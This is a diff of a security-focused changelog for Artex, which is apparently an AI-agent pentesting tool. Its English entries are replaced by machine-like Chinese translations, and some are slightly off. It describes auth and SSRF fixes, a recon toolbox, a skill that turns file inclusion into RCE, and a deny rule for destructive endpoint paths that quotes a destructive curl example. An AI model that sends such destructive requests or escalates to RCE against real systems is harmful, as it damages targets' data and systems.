+- **登录速率限制**：`POST /api/auth/login` 允许每个客户端 IP 每分钟 10 次尝试。下一次尝试得到 429，带有 `Retry-After` 标头（秒）和 JSON 错误，并且 IP 被阻止 1 分钟。被阻止时的每次尝试以及之后的每次阻止都会使等待时间加倍，最多 15 分钟。成功登录会清除 IP 计数。没有针对每个帐户的锁定，因此登录失败无法将管理员锁定在其他地址之外。该状态位于内存中：重启会将其清除，空闲 15 分钟的 IP 将被丢弃，最多跟踪 10,000 个 IP（首先丢弃最近最少看到的 IP）。 IP 是 TCP 对等点地址，`X-Forwarded-For` 被忽略，除非该对等点在新的 `ARTEX_TRUSTED_PROXIES` 中列出（逗号分隔的 CIDR，默认为空，由 `docker-compose.yml` 传递）。对于列出的对等点，标头从右侧读取，第一个不可信代理的地址是客户端；客户端在左侧添加的条目永远不会被使用。在反向代理后面进行设置：否则每个客户端都拥有代理的地址并共享一个预算，并且通过代理登录失败的攻击者会阻止真实用户（包括管理员）长达 15 分钟。 README nginx 示例现在发送 `X-Forwarded-For`。
+- **`GET /api/health` 对匿名调用者隐藏版本**：如果没有有效令牌，它仅应答 `{"ok":true}`。使用令牌（Web UI 为顶部栏中的版本发送一个令牌），答案不变：`ok`、`service` 和 `version`。
 
 ## [0.5.0] - 2026-11-04
 
-Ollama support, a setup token for the first-run claim, secret scrubbing for child processes, a Docker image that builds from a fresh clone, Go 1.26.10 and Node 22, and race and shellcheck runs in CI. Entries marked "direct commit" landed on `main` without a pull request.
+Ollama 支持、首次运行声明的设置令牌、子进程的秘密清理、从新克隆构建的 Docker 映像、Go 1.26.10 和 Node 22，以及在 CI 中运行的 race 和 shellcheck。标记为“直接提交”的条目无需拉取请求即可登陆 `main`。
 
-### Added
+### 已添加
 
-- **Ollama support**: an `ollama` LLM profile format for a local or LAN Ollama server. Keyless by design: no API key is needed, `OPENAI_API_KEY` is never inherited, the base URL defaults to `http://127.0.0.1:11434/v1` and is normalized to the `/v1` root, and the profile works in the failover pool, task LLM chains, model listing and connection tests. Contributed by @glauberportella (#128).
-- **Setup token for first-run setup**: while no admin password is set, the server generates a random 128-bit one-time token at startup and prints it to its log (`docker compose logs artex | grep "Setup token"`). The `/setup` page has a field for it, `POST /api/auth/init` requires it (`setup_token`, compared in constant time, 403 when missing or wrong), and it is cleared once the password is stored (#137).
-- **`ARTEX_BIND_ADDR`**: the address `docker-compose.yml` publishes the web UI on, default `127.0.0.1` (#137).
+- **Ollama 支持**：本地或 LAN Ollama 服务器的 `ollama` LLM 配置文件格式。无密钥设计：不需要 API 密钥，`OPENAI_API_KEY` 永远不会被继承，基础 URL 默认为 `http://127.0.0.1:11434/v1` 并标准化为 `/v1` 根，配置文件在故障转移池、任务 LLM 链、模型列表和连接测试中工作。由@glauberportella (#128) 贡献。
+- **首次运行设置的设置令牌**：虽然未设置管理员密码，但服务器会在启动时生成一个随机的 128 位一次性令牌并将其打印到其日志 (`docker compose logs artex | grep "Setup token"`)。 `/setup` 页有一个字段，`POST /api/auth/init` 需要它（`setup_token`，以恒定时间比较，丢失或错误时为 403），并且一旦存储密码（#137），它就会被清除。
+- **`ARTEX_BIND_ADDR`**：地址 `docker-compose.yml` 发布 Web UI，默认 `127.0.0.1` (#137)。
 
-### Security
+### 安全性
 
-- **First-run claim**: before, anyone who reached port 8787 on a fresh install before the operator could set the admin password. Init now needs the setup token above, and Docker installs publish 8787 on `127.0.0.1` by default; set `ARTEX_BIND_ADDR=0.0.0.0` in `.env`, or use a reverse proxy or SSH tunnel, for remote access (#137).
-- **Startup secrets removed from the environment**: `ARTEX_PG_DSN`, `ANTHROPIC_API_KEY` and `OPENAI_API_KEY` are unset inside `server.New` after they are read and before the MCP discovery goroutine and the task resume loop start, so agent shells, MCP stdio servers and custom tools spawned afterwards no longer inherit them (#136). The binary passes the option that enables this, but `New` did not apply its options, so the scrub from #136 never ran until #146 fixed it (#146). See Known issues for what this does not cover.
-- **Saved API keys go only to their own endpoint**: `POST /api/llm/test` and `POST /api/llm/models` used a saved key (the profile's, or the global one) for any `base_url` in the request body, so a crafted request could send it to another host. A saved key is now sent only when the request's provider and normalized base URL match the ones it was saved for; otherwise the request must carry `api_key` (#142).
-- **`ARTEX_LLM_PROVIDER` is matched case-insensitively**: `Ollama` or a value with surrounding spaces fell through to the Anthropic default and sent `ANTHROPIC_API_KEY` to the configured base URL (#140).
+- **首次运行声明**：之前，任何在全新安装中到达端口 8787 的人都可以在操作员设置管理员密码之前进行操作。 Init现在需要上面的setup token，Docker默认在`127.0.0.1`上安装publish 8787；在 `.env` 中设置 `ARTEX_BIND_ADDR=0.0.0.0`，或使用反向代理或 SSH 隧道进行远程访问 (#137)。
+- **从环境中删除的启动机密**：`ARTEX_PG_DSN`、`ANTHROPIC_API_KEY` 和 `OPENAI_API_KEY` 在读取后、MCP 发现 goroutine 和任务恢复循环启动之前在 `server.New` 内取消设置，因此之后生成的代理 shell、MCP stdio 服务器和自定义工具不再继承它们 (#136)。二进制文件传递了启用此功能的选项，但 `New` 没有应用其选项，因此 #136 中的清理从未运行，直到 #146 修复它 (#146)。请参阅已知问题了解本文未涵盖的内容。
+- **保存的 API 密钥仅发送到它们自己的端点**：`POST /api/llm/test` 和 `POST /api/llm/models` 对请求正文中的任何 `base_url` 使用保存的密钥（配置文件的或全局的密钥），因此精心设计的请求可以将其发送到另一台主机。现在，仅当请求的提供者和规范化基 URL 与其保存的提供者和规范化基 URL 匹配时，才会发送保存的密钥；否则请求中必须携带`api_key` (#142)。
+- **`ARTEX_LLM_PROVIDER` 不区分大小写**：`Ollama` 或周围有空格的值落入 Anthropic 默认值，并将 `ANTHROPIC_API_KEY` 发送到配置的基础 URL (#140)。
 
-### Fixed
+### 固定
 
-- **Ollama base URL on the environment path**: `ARTEX_LLM_BASE_URL=http://host:11434` is normalized to the `/v1` root the same way the saved-profile path already was, so a LAN Ollama server configured through the environment no longer answers 404 on chat (direct commit 1c35c9c).
-- **Malformed `config.json` is an error**: `config.Load` used to ignore a parse error and treat the file as missing, which surfaced as a misleading "no database config found" or a silently ignored `skill_dir`. A read or parse error is now returned with the file path and startup exits (#141).
-- **`install.sh` escapes what it writes**: the local install writes `config.json` string values through a JSON escaper and requires a numeric port; the Docker install escapes `\`, `|` and `&` in the Postgres password and API key before the `.env` substitution (#141).
-- **`scripts/backup.sh --keep 0` is rejected**: it used to delete every dump, including the one just written, and still report success. Values with a leading zero are rejected too (#139).
-- **`backups/` is ignored again**: a missing newline had merged it into the previous `.gitignore` line, so database dumps showed up as untracked files (#138).
+- **Ollama 在环境路径上基于 URL**：`ARTEX_LLM_BASE_URL=http://host:11434` 标准化为 `/v1` 根，与保存的配置文件路径相同，因此通过环境配置的 LAN Ollama 服务器不再在聊天时回答 404（直接提交 1c35c9c）。
+- **格式错误的 `config.json` 是一个错误**：`config.Load` 用于忽略解析错误并将文件视为丢失，这表现为误导性的“未找到数据库配置”或默默忽略的 `skill_dir`。现在，读取或解析错误随文件路径一起返回，并且启动退出 (#141)。
+- **`install.sh` 对其写入的内容进行转义**：本地安装通过 JSON 转义器写入 `config.json` 字符串值，并且需要数字端口； Docker 安装在 `.env` 替换 (#141) 之前对 Postgres 密码和 API 密钥中的 `\`、`|` 和 `&` 进行转义。
+- **`scripts/backup.sh --keep 0` 被拒绝**：它用于删除每个转储，包括刚刚写入的转储，并且仍然报告成功。带有前导零的值也会被拒绝 (#139)。
+- **`backups/` 再次被忽略**：丢失的换行符已将其合并到之前的 `.gitignore` 行中，因此数据库转储显示为未跟踪的文件 (#138)。
 
-### Build and CI
+### 构建和持续集成
 
-- **The image is built from the checkout instead of pulled**: `docker-compose.yml` no longer references the `autumn27/artex` namespace, whose repository is gone and whose name its holder could republish at any time. `install.sh` and `update.sh` build the image locally (direct commit 1ed154e).
-- **A fresh clone builds the image**: the Dockerfile copied a prebuilt `dist/<arch>/artex` that a clean checkout does not have. It is now a multi-stage build: a Node 22 stage runs the frontend static export, a Go 1.26 stage runs `build.sh` with the release binaries job's flags (CGO-free cross-compile, `-trimpath`, version stamp), and the runtime stage copies the result (#147).
-- **`update.sh` refuses to rebuild stale code**: when `git pull --ff-only` fails on a diverged clone (including every clone made before the 2026-10-23 history rewrite), it now stops with recovery commands instead of warning, rebuilding the old tree and printing "Build complete" (direct commit 1ed154e).
-- **CI runs the race detector and shellcheck**: `go test -race -p 1` over every package with tests except `./server`, and `shellcheck -S warning` on `install.sh`, `update.sh`, `start.sh` and `scripts/backup.sh` (#144). The race run uses its own database (direct commit 0477751).
+- **图像是从结账构建的，而不是拉取的**：`docker-compose.yml` 不再引用 `autumn27/artex` 命名空间，其存储库已消失，其名称的持有者可以随时重新发布。 `install.sh` 和 `update.sh` 在本地构建映像（直接提交 1ed154e）。
+- **新克隆构建映像**：Dockerfile 复制了干净签出所没有的预构建 `dist/<arch>/artex`。现在它是一个多阶段构建：Node 22 阶段运行前端静态导出，Go 1.26 阶段使用发布二进制文件作业的标志（CGO 无交叉编译、`-trimpath`、版本标记）运行 `build.sh`，运行时阶段复制结果 (#147)。
+- **`update.sh` 拒绝重建过时代码**：当 `git pull --ff-only` 在分歧克隆（包括 2026 年 10 月 23 日历史重写之前创建的每个克隆）失败时，它现在会停止并显示恢复命令而不是警告，重建旧树并打印“构建完成”（直接提交 1ed154e）。
+- **CI 运行竞争检测器和 shellcheck**：`go test -race -p 1` 对每个包进行测试，除了 `./server` 和 `install.sh`、`update.sh`、`start.sh` 和 `scripts/backup.sh` (#144) 上的 `shellcheck -S warning`。比赛使用自己的数据库（直接提交0477751）。
 
-### Upgrades
+### 升级
 
-- **Go 1.26.10** in `go.mod` (was 1.26.3), and **`golang.org/x/net` v0.62.0** (was v0.58.0), which raised x/crypto to 0.58.0, x/text to 0.43.0, x/sys to 0.49.0, x/sync to 0.24.0, x/mod to 0.41.0 and x/tools to 0.51.0 (#145).
-- **Node 22 in the runtime image**: NodeSource `setup_22.x` instead of the end-of-life `setup_20.x`, matching CI and the release workflow (#143).
+- **在`go.mod`（原为1.26.3）和**`golang.org/x/net` v0.62.0**（原为v0.58.0）中执行1.26.10**，将x/crypto提升为0.58.0，x/text提升为0.43.0，x/sys提升为0.49.0， x/sync 至 0.24.0、x/mod 至 0.41.0 以及 x/tools 至 0.51.0 (#145)。
+- **运行时映像中的节点 22**：NodeSource `setup_22.x` 而不是生命周期终止的 `setup_20.x`，匹配 CI 和发布工作流程 (#143)。
 
-### Known issues
+### 已知问题
 
-- **The secret scrub has limits**: `os.Unsetenv` changes only the Go runtime's copy, so a process running as the same user can still read `/proc/<pid>/environ` of the server (and, in Docker, of PID 1, `start.sh`). Other variables that may carry credentials, such as `ARTEX_LLM_PROXY`, are not scrubbed.
-- **The LLM test and model-list endpoints still take `proxy` from the request**, so a saved key can travel through a request-supplied proxy when the base URL is plain HTTP.
-- **Postgres passwords with URL-special characters** (`@`, `/`, `#`, `?`) break the `ARTEX_PG_DSN` that `docker-compose.yml` builds by interpolation, and Compose interpolates `$` in `.env`.
-- **The build context includes local secrets**: `.dockerignore` does not exclude `.env`, `config.json` or `jwt.key`, so the build stage's `COPY . .` puts them in a build-stage layer of the local builder cache. They are not copied into the final image.
-- **Image supply chain**: the recon tools are downloaded at pinned versions but not checksum-verified, sqlmap tracks its default branch, and the Playwright packages are installed at `@latest`. Draft #127 proposes checksum verification.
-- **No Docker image is published for this release**: the release workflow's `docker` job only runs when `DOCKERHUB_ENABLED` is set, and it still downloads prebuilt binaries into `dist/` that the Dockerfile no longer uses. Build the image from the checkout with `docker compose up -d --build`.
-- **CI gaps**: there is no `docker build` job. Four tests skip themselves (fresh-database or timing failures, see #9).
-- **Reported and not fixed in this release**: `list_task_credentials` emits an invalid `"required": [""]` schema that strict LLM providers reject (#130), and the MCP Streamable HTTP client fails against servers that only support protocol version 2025-11-25 (#131; fix proposed in #132).
+- **秘密清理有限制**：`os.Unsetenv` 仅更改 Go 运行时的副本，因此以同一用户身份运行的进程仍然可以读取服务器的 `/proc/<pid>/environ`（以及在 Docker 中，PID 1、`start.sh`）。其他可能携带凭据的变量（例如 `ARTEX_LLM_PROXY`）不会被清除。
+- **LLM 测试和模型列表端点仍然从请求中获取 `proxy`**，因此当基本 URL 是纯 HTTP 时，保存的密钥可以通过请求提供的代理进行传输。
+- **带有 URL 特殊字符的 Postgres 密码**（`@`、`/`、`#`、`?`）会破坏 `docker-compose.yml` 通过插值构建的 `ARTEX_PG_DSN`，并且 Compose 将 `$` 插值到 `.env` 中。
+- **构建上下文包含本地机密**：`.dockerignore` 不排除 `.env`、`config.json` 或 `jwt.key`，因此构建阶段的 `COPY . .` 将它们放入本地构建器缓存的构建阶段层中。它们不会复制到最终图像中。
+- **图像供应链**：侦察工具以固定版本下载，但未经过校验和验证，sqlmap 跟踪其默认分支，Playwright 软件包安装在 `@latest`。草案 #127 提出校验和验证。
+- **此版本没有发布 Docker 映像**：发布工作流的 `docker` 作业仅在设置 `DOCKERHUB_ENABLED` 时运行，并且它仍然将预构建的二进制文件下载到 Dockerfile 不再使用的 `dist/` 中。使用 `docker compose up -d --build` 从结帐构建图像。
+- **CI 差距**：没有 `docker build` 作业。四个测试会自行跳过（新数据库或计时失败，请参阅 #9）。
+- **已报告但未在此版本中修复**：`list_task_credentials` 发出无效的 `"required": [""]` 架构，严格的 LLM 提供程序会拒绝 (#130)，并且 MCP Streamable HTTP 客户端在仅支持协议版本 2025-11-25 的服务器上失败（#131；#132 中建议的修复）。
 
 ## [0.4.0] - 2026-10-23
 
-First release of this fork. The engine underneath is still upstream's, but this tree carries a long stretch of operational work on top of it: a recon toolbox and skills, findings discipline, cost accounting, and container packaging.
+该分叉的首次发布。下面的引擎仍然是上游的，但是这棵树在其顶部承载了很长一段操作工作：侦察工具箱和技能、发现规则、成本核算和容器包装。
 
-### Added
+### 已添加
 
-- **Recon toolbox in the image**: nuclei, httpx, subfinder, katana, ffuf and dalfox installed at release-pinned versions, plus a sqlmap checkout that tracks the default branch, each smoke-tested at build time (run once, not checksum-verified), so hunt workers can call them directly (#112). Checksum verification arrives with #127.
-- **Recursive recon skill** (`bbot-recon`): bbot v3.0.2 in its own virtualenv with module dependencies preinstalled. Policy-gated modes (passive seeds-only when scanners are banned, active-safe, loud only on explicit permission) and JSONL ingestion into the facts graph (#118).
-- **php2shell skill**: turns a file-inclusion finding into verified RCE through the session.upload_progress chain, lab first and gated on program policy (#113).
-- **Code audit and reverse-engineering skills** (#55, #77).
-- **Goal ambiguity gate**: task creation rejects goals that name no target and goals under 80 characters; `[targetless]` opts out for tasks that legitimately have none (#111).
-- **LLM chain hardening**: consecutive-failure escalation across the ordered profile chain, plus per-intent profile rotation with a strict round-robin (`llm_rotate`) (#111, #114).
-- **Stagnation warning**: the graph overview tells a worker when it has repeated the same direction without producing findings (#111).
-- **Per-task credentials vault**: accounts stored per task, agent-generated passwords allowed, injected into the worker context and managed from the task page.
-- **Cost ledger**: token spend metered per call, with usage surfaced in the UI and judge/fallback calls counted separately (#71, #74).
-- **Backup script and MCP health reporting** (#43, #44).
-- **Ask-operator tool with environment handoff** (#45, #57).
-- **DrostBench corpus and benchmark harness** (#59, #95, #96, #97, #98).
-- **One database per test package**, removing cross-package test races (#82).
+- **图中的 Recon 工具箱**：nuclei、httpx、subfinder、katana、ffuf 和 dalfox 安装在发布固定版本上，加上一个跟踪默认分支的 sqlmap checkout，每个在构建时都进行了冒烟测试（运行一次，不进行校验和验证），因此狩猎工作人员可以直接调用它们（#112）。校验和验证随 #127 一起到达。
+- **递归侦察技能** (`bbot-recon`)：bbot v3.0.2 在其自己的 virtualenv 中，并预安装了模块依赖项。策略门控模式（仅当扫描仪被禁止时被动种子，主动安全，仅在明确许可时大声）和 JSONL 摄取到事实图（#118）。
+- **php2shell 技能**：通过 session.upload_progress 链将文件包含结果转换为经过验证的 RCE，首先是实验室，并根据程序策略 (#113) 进行门控。
+- **代码审核和逆向工程技能**（#55、#77）。
+- **目标模糊门**：任务创建拒绝未命名目标和80个字符以下的目标； `[targetless]` 选择退出合法没有任务 (#111)。
+- **LLM 链强化**：有序配置文件链上的连续故障升级，加上严格循环的按意图配置文件旋转 (`llm_rotate`)（#111、#114）。
+- **停滞警告**：图表概述会告诉工作人员何时重复相同的方向而没有产生结果 (#111)。
+- **每个任务凭证库**：每个任务存储的帐户，允许代理生成的密码，注入工作上下文并从任务页面进行管理。
+- **成本分类账**：每次调用计量代币支出，使用情况显示在 UI 中，并且 judge/fallback 调用单独计数（#71、#74）。
+- **备份脚本和 MCP 运行状况报告**（#43、#44）。
+- **具有环境切换功能的询问操作员工具**（#45、#57）。
+- **DrostBench 语料库和基准测试工具**（#59、#95、#96、#97、#98）。
+- **每个测试包一个数据库**，删除跨包测试竞赛 (#82)。
 
-### Changed
+### 改变了
 
-- **Norma upgraded to v0.4.4**: per-task process-tree memory watchdog, UTF-8 aligned output truncation, non-interactive subprocess environments, message_delta usage recovery, and streaming fixes (#121).
-- **Planner quiet mode** for less narration during long runs (#81, #88).
-- **Findings discipline**: proof-basis gates, measured impact, adversarial verification and dedup rules decide what a finding must contain before it is reported (#51, #53, #63, #69).
-- **Prompt-injection hardening** on seed material and MCP tool descriptions (#49).
-- **Pause preserves the task timeout budget**, and paused time is frozen in the task clock (#2, #110).
-- **Deadline contract** in the executor seeds (#65).
-- **Task detail metrics and outcome cards** summarise a finished run (#92, #102).
-- **Skill-gap and loop-contract reporting** for the planner (#104, #106); the RSI notes land as documentation in #108.
+- **Norma 升级到 v0.4.4**：每任务进程树内存看门狗、UTF-8 对齐输出截断、非交互式子进程环境、message_delta 使用恢复和流修复 (#121)。
+- **规划器安静模式**可减少长时间运行时的旁白（#81、#88）。
+- **调查结果纪律**：证据基础门、测量影响、对抗性验证和重复数据删除规则决定调查结果在报告之前必须包含的内容（#51、#53、#63、#69）。
+- **对种子材料和 MCP 工具描述 (#49) 进行快速注射硬化**。
+- **暂停保留任务超时预算**，暂停时间冻结在任务时钟中（#2、#110）。
+- **执行者种子中的截止日期合同** (#65)。
+- **任务详细指标和结果卡**总结已完成的运行（#92、#102）。
+- **针对规划者的技能差距和循环合同报告**（#104、#106）； RSI 注释作为 #108 中的文档。
 
-### Removed
+### 已删除
 
-- **In-app self-update and the automatic version check**: the update source was hard-coded to a repository that no longer exists, and its checksums came from the same release. The `selfupdate` package, the `/api/update/*` endpoints, the top-bar update badge and the "Version & Updates" settings card are gone; `start.sh` / `start.bat` now only restart the process after a crash. Upgrade with `update.sh` or a release archive. (#125, contributed by @stevenAthompson)
+- **应用内自我更新和自动版本检查**：更新源被硬编码到不再存在的存储库，其校验和来自同一版本。 `selfupdate` 包、`/api/update/*` 端点、顶栏更新徽章和“版本和更新”设置卡都消失了； `start.sh` / `start.bat` 现在仅在崩溃后重新启动进程。使用 `update.sh` 或发布存档进行升级。 （#125，由@stevenAthompson 贡献）
 
 ## [0.3.15] - 2026-10-07
 
-### Interception
+### 拦截
 
-#### Added
+#### 已添加
 
-- **Added a built-in interception rule for delete-style endpoint paths**: the previous built-in HTTP destructive rules only matched the DELETE **method**, while most applications trigger deletion via GET/POST, so calls like `curl 'http://t/api/user/delete?id=1'` would really delete target data. A new `deny` rule now covers `/delete /del /remove /unlink /erase /destroy` (the verb must be followed by a separator, so `/delivery`, `/details`, `/delta` are not falsely blocked). Existing instances get it after upgrading too; it can be disabled or deleted under "System → Command Interception".
-- **Token usage of model fallback approvals can now be viewed separately**: approval calls previously had no independent metering, so usage could only be guessed. It is now metered on its own — under the "Model fallback approval" toggle in "System → Command Interception" there is a new usage card with cumulative stats for five items — calls, input, output, and cache read/write — plus a mini bar chart of daily consumption over the last 30 days.
+- **添加了删除样式端点路径的内置拦截规则**：之前内置的HTTP破坏性规则仅匹配DELETE **方法**，而大多数应用程序通过GET/POST触发删除，因此像`curl 'http://t/api/user/delete?id=1'`这样的调用确实会删除目标数据。新的 `deny` 规则现在涵盖 `/delete /del /remove /unlink /erase /destroy`（动词后面必须跟分隔符，因此 `/delivery`、`/details`、`/delta` 不会被错误阻止）。现有实例升级后也可以获得它；可以在“系统→命令拦截”下禁用或删除它。
+- **现在可以单独查看模型后备批准的令牌使用情况**：批准调用以前没有独立计量，因此只能猜测使用情况。现在，它可以自行计量 - 在“系统→命令拦截”中的“模型回退批准”切换下，有一个新的使用卡，其中包含五个项目的累积统计数据 - 调用、输入、输出和缓存 read/write - 以及过去 30 天内每日消耗的迷你条形图。
 
-### Vulnerability push
+### 漏洞推送
 
-#### Added
+#### 已添加
 
-- **Vulnerability findings can be pushed to IM**: a new "System → Notification Push" page lets you push scan findings to six channels: **DingTalk, Feishu, WeCom, generic Webhook, Telegram, and email**. Any number of instances per type, each with its own enable/disable, rate limiting, and filter rules.
-- **Delivery timing has realtime and digest modes**: realtime mode sends each hit as it happens; digest mode merges them into one message on a global cycle (default 30 minutes), with the new count and severity distribution at the top. For "High-severity realtime, everything else digested", create two channels and configure them separately.
-- **Filter rules support four dimensions**: minimum severity, restricting task / asset scope, vulnerability type keyword inclusion and exclusion (exclusion wins), and whether to receive handling-status changes (default off). Messages carry a "View details" button whose target URL comes from the global "back-link address" setting; leave it empty to omit the button.
-- **Delivery history and manual resend**: lists each delivery's status, attempt count, failure reason, and channel, filterable by channel and status; failed items can be resent with one click (resending resets the retry count).
-- **Channel credentials are masked on display**: Webhook URLs, signing secrets, Bot Tokens, SMTP passwords, etc. are only shown as masked values with a trailing hint; submitting the masked value unchanged means "do not modify", while clearing the input deletes the field.
+- **漏洞发现可推送至即时通讯**：新增“系统→通知推送”页面，可将扫描结果推送至六种渠道：**钉钉、飞书、微信、通用Webhook、Telegram、邮件**。每种类型有任意数量的实例，每个实例都有自己的 enable/disable、速率限制和过滤规则。
+- **传送计时有实时和摘要模式**：实时模式在每次点击发生时发送；摘要模式将它们合并为全局周期（默认 30 分钟）的一条消息，新的计数和严重性分布位于顶部。对于“高严重性实时，其他一切都已消化”，创建两个通道并单独配置它们。
+- **过滤规则支持四个维度**：最低严重性、限制任务/资产范围、漏洞类型关键字包含和排除（排除获胜）以及是否接收处理状态更改（默认关闭）。消息带有“查看详细信息”按钮，其目标 URL 来自全局“反向链接地址”设置；将其留空以省略该按钮。
+- **投递历史记录和手动重发**：列出每次投递的状态、尝试次数、失败原因和渠道，可按渠道和状态进行过滤；失败的项目可以一键重新发送（重新发送会重置重试计数）。
+- **通道凭据在显示时被屏蔽**：Webhook URL、签名机密、机器人令牌、SMTP 密码等仅显示为带有尾随提示的屏蔽值；提交未更改的屏蔽值意味着“不修改”，而清除输入会删除该字段。
 
-#### Fixed
+#### 固定
 
-> This section is the outcome of a security audit round after the feature's initial release: every item was reproduced first, then fixed, then given a regression test.
+> 本节是该功能首次发布后一轮安全审核的结果：首先复制每个项目，然后修复，然后进行回归测试。
 
-- **Fixed a mask bypass via "change the target URL, keep the credentials" (Critical)**: config merging preserved the stored value for any "unmentioned key", so changing only the address while saying nothing about credentials would make the server send the real stored credentials to an arbitrary address, completely silently. Now, once the target address changes, every credential field must be stated explicitly — provide a new value, or explicitly leave it empty to indicate it is no longer needed.
-- **Fixed markdown-based channels performing zero escaping of untrusted content**: vulnerability titles and summaries come from model output, and asset URLs come from scan results, so crafted titles would render as clickable external links in DingTalk / WeCom / Feishu, and image syntax would be fetched by clients at render time, leaking the reader's IP. Now everything is single-lined + markdown metacharacters are escaped, and escaping happens at each channel's render exit point rather than in the shared title function.
-- **Fixed the SSRF surface of delivery addresses**: previously loopback, internal, and cloud metadata addresses were all deliverable, and the first 200 bytes of a failed response body went into `last_error` and were echoed in the delivery history, forming a semi-blind read primitive. Defenses now apply **at the dial stage**, covering DNS rebinding and rejecting cross-host redirects; loopback and link-local addresses require explicitly setting `ARTEX_NOTIFY_ALLOW_LOCAL=1`, while RFC1918 private networks are still allowed (self-hosted internal SMTP relays are common).
-- **Fixed push credentials leaking through error messages**: DingTalk's `access_token`, WeCom's `key`, and Telegram's bot token all live in the URL, and on delivery failure the full URL flowed into four places: `last_error`, delivery history, server logs, and frontend messages. Now uniformly redacted, keeping only `scheme://host` and the underlying reason.
-- **Fixed silent loss when a truncated digest message marked the whole batch as sent**: truncated-off vulnerabilities were neither in the message nor in the failure list, yet the delivery history showed success. Packing is now done **per whole item** — only those packed into this message are marked; the rest go back to the queue to continue in the next message without consuming retry attempts, and the message header states how many more will follow.
-- **Fixed a typo in the minimum severity threshold silently disabling the filter**: when `min_severity` was mistyped as something like `hgih`, the unknown severity's ordinal was 0, the check degenerated to always-true, and users who thought they would only receive High-severity findings actually got every vulnerability poured into the group. The write path now validates the value and lists the allowed options.
-- **Fixed `rate_per_min = 0` (no rate limit) being unreachable**: the storage layer silently rewrote an explicit 0 to the default, so operators who thought they had lifted rate limiting were still throttled. The default is now filled in at the API layer when the field is absent.
-- **Fixed digest channels completely bypassing the token bucket**: `rate_per_min` previously had no effect at all in digest mode. The number of claimed items is now constrained by both this round's budget and an in-memory upper bound.
-- **Fixed failure handling judging by the batch's maximum attempt count, dragging new deliveries down with old ones**: an old delivery retried twice would pull brand-new deliveries in the same batch into failed, permanently losing new vulnerabilities before they used a single retry. Now decided per item.
-- **Fixed deliveries with unparseable snapshots in a digest batch being silently marked successful**: these items were skipped at the render stage but counted as successful along with the batch. They are now explicitly marked failed with a reason.
-- **Fixed a single channel's per-round delivery count potentially exceeding the lease duration**: in multi-instance deployments, rows whose leases expired would be re-claimed, sent twice, and have their attempt counts incremented twice. The per-round cap is now derived from "lease / per-send timeout", and assertions pin down the relationship between these constants.
-- **Fixed Telegram truncation potentially cutting through HTML entities**: truncation avoided half-tags but not entity fragments like `&amp`, which could make the parser reject the **entire** message. Both are now avoided.
-- **Fixed the email channel treating transient SMTP failures as permanent**: greylisting `450`-style 4xx replies are temporary rejections that should be retried later, but they were all judged dead before — servers with greylisting enabled would fail every push after its first attempt. Now distinguished by the first digit of the reply code: 4xx is retryable, 5xx is permanent.
-- **Fixed masked literals actually being written to the database when submitting nested structures**: object fields like `webhook.headers` can only be masked or submitted as a whole; stuffing the mask sentinel inside an object would be stored as a real value, silently breaking authentication. Such submissions are now explicitly rejected.
+- **通过“更改目标 URL，保留凭据”修复了掩码绕过（严重）**：配置合并保留了任何“未提及的密钥”的存储值，因此仅更改地址而不提及凭据将使服务器将真实存储的凭据发送到任意地址，完全静默。现在，一旦目标地址发生变化，每个凭证字段都必须明确声明 - 提供一个新值，或者明确将其留空以表明不再需要它。
+- **修复基于markdown的渠道对不可信内容进行零转义**：漏洞标题和摘要来自模型输出，资产URL来自扫描结果，因此精心制作的标题将在钉钉/微信/飞书中呈现为可点击的外部链接，并且图像语法将在渲染时被客户端获取，从而泄露读者的IP。现在一切都是单行+ Markdown 元字符被转义，并且转义发生在每个通道的渲染出口点，而不是在共享标题函数中。
+- **修复了传递地址的SSRF表面**：之前环回、内部和云元数据地址都是可传递的，失败的响应正文的前200字节进入`last_error`并在传递历史中回显，形成半盲读原语。现在，防御措施适用于**拨号阶段**，涵盖 DNS 重新绑定和拒绝跨主机重定向；环回和链路本地地址需要显式设置 `ARTEX_NOTIFY_ALLOW_LOCAL=1`，而仍然允许 RFC1918 专用网络（自托管内部 SMTP 中继很常见）。
+- **修复了通过错误消息泄漏的推送凭据**：钉钉的 `access_token`、WeCom 的 `key` 和 Telegram 的机器人令牌都位于 URL 中，并且在传递失败时，完整的 URL 流入四个位置：`last_error`、传递历史记录、服务器日志和前端消息。现在统一编辑，只保留`scheme://host`和根本原因。
+- **修复了当截断的摘要消息将整批消息标记为已发送时的静默丢失**：截断的漏洞既不在消息中，也不在失败列表中，但传递历史记录显示成功。现在，**对整个项目进行打包** — 仅对打包到此消息中的项目进行标记；其余的返回到队列以继续下一条消息，而不消耗重试尝试，并且消息标头说明接下来还有多少消息。
+- **修复了最低严重性阈值中静默禁用过滤器的拼写错误**：当 `min_severity` 被错误地输入为 `hgih` 之类的内容时，未知严重性的序数为 0，检查退化为始终为真，而那些认为自己只会收到高严重性结果的用户实际上将每个漏洞都倒入了组中。写入路径现在验证该值并列出允许的选项。
+- **修复了 `rate_per_min = 0`（无速率限制）无法访问的问题**：存储层默默地将显式 0 重写为默认值，因此认为自己已解除速率限制的操作员仍然受到限制。当该字段不存在时，现在会在 API 层填充默认值。
+- **修复了完全绕过令牌桶的摘要通道**：`rate_per_min` 以前在摘要模式下根本没有效果。已认领的物品数量现在受到本轮预算和内存上限的限制。
+- **修复了根据批次的最大尝试计数判断的失败处理，将新的交付拖到旧的交付**：重试两次的旧交付将使同一批次中的全新交付失败，在使用单次重试之前永久丢失新漏洞。现在按项目决定。
+- **修复了摘要批次中不可解析快照的交付被默默标记为成功的问题**：这些项目在渲染阶段被跳过，但与批次一起被视为成功。它们现在被明确标记为失败并有原因。
+- **修复了单个通道的每轮交付计数可能超过租约期限的问题**：在多实例部署中，租约到期的行将被重新声明、发送两次，并且其尝试计数会增加两次。每轮上限现在源自“租用/每次发送超时”，并且断言确定了这些常量之间的关系。
+- **修复了 Telegram 截断可能会切断 HTML 实体的问题**：截断避免了半标签，但避免了像 `&amp` 这样的实体片段，这可能会使解析器拒绝**整个**消息。现在两者都被避免了。
+- **修复了将暂时性 SMTP 故障视为永久性故障的电子邮件通道**：灰名单 `450` 样式的 4xx 回复是临时拒绝，应稍后重试，但它们之前都被判定为死亡 — 启用灰名单的服务器在第一次尝试后每次推送都会失败。现在通过回复代码的第一个数字来区分：4xx 是可重试的，5xx 是永久的。
+- **修复了提交嵌套结构时实际写入数据库的屏蔽文字**：像 `webhook.headers` 这样的对象字段只能屏蔽或作为整体提交；将掩码哨兵填充到对象中将被存储为真实值，从而默默地破坏身份验证。此类意见现在已被明确拒绝。
 
-#### Design notes
+#### 设计笔记
 
